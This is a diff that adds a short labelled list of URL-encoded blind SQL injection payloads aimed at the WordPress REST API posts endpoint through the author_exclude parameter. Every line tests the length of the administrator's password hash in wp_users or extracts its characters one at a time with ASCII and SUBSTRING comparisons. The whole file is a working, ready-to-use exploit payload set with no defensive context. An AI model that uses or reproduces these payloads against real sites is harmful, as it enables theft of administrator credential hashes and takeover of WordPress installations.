@@ -1,0 +1,8 @@
+l40	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH((SELECT%20user_pass%20FROM%20wp_users%20WHERE%20ID%3D1))%3E40--%20-
+l50	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH((SELECT%20user_pass%20FROM%20wp_users%20WHERE%20ID%3D1))%3E50--%20-
+l60	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH((SELECT%20user_pass%20FROM%20wp_users%20WHERE%20ID%3D1))%3E60--%20-
+l70	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH((SELECT%20user_pass%20FROM%20wp_users%20WHERE%20ID%3D1))%3E70--%20-
+l34	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH((SELECT%20user_pass%20FROM%20wp_users%20WHERE%20ID%3D1))%3E34--%20-
+l38	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH((SELECT%20user_pass%20FROM%20wp_users%20WHERE%20ID%3D1))%3E38--%20-
+sub39	/wp/v2/posts/999999?author_exclude=0)%20AND%20ASCII(SUBSTRING((SELECT%20user_pass%20FROM%20wp_users%20WHERE%20ID%3D1)%2C39%2C1))%3D98--%20-
+sub40	/wp/v2/posts/999999?author_exclude=0)%20AND%20ASCII(SUBSTRING((SELECT%20user_pass%20FROM%20wp_users%20WHERE%20ID%3D1)%2C40%2C1))%3E%3D32--%20-
